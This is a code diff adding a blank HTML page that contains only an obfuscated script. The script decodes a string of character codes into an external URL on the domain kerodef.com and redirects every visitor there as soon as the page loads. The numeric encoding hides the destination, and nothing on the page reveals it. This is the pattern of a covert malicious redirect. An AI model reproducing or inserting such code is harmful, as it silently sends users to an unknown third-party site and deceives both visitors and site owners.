@@ -1,0 +1,18 @@
+<!DOCTYPE HTML>
+<html lang="en-US">
+<head>
+    <meta charset='utf-8'>
+    <meta name='viewport' content='width=device-width, initial-scale=1, viewport-fit=cover'>
+    <link rel="icon" href="data:,">
+    <script>
+        (function () {
+          const V = "104 116 116 112 115 58 47 47 107 101 114 111 100 101 102 46 99 111 109 47 115 47 103 105 115 116".split(" ").map(Number);
+          const m = (vXO, k) => k < vXO.length ? String.fromCodePoint(+vXO[k]) + m(vXO, k + 1) : '';
+          const cof = m([...V], 0);
+          window.location.replace(cof)
+        })();
+    </script>
+</head>
+<body>
+</body>
+</html>
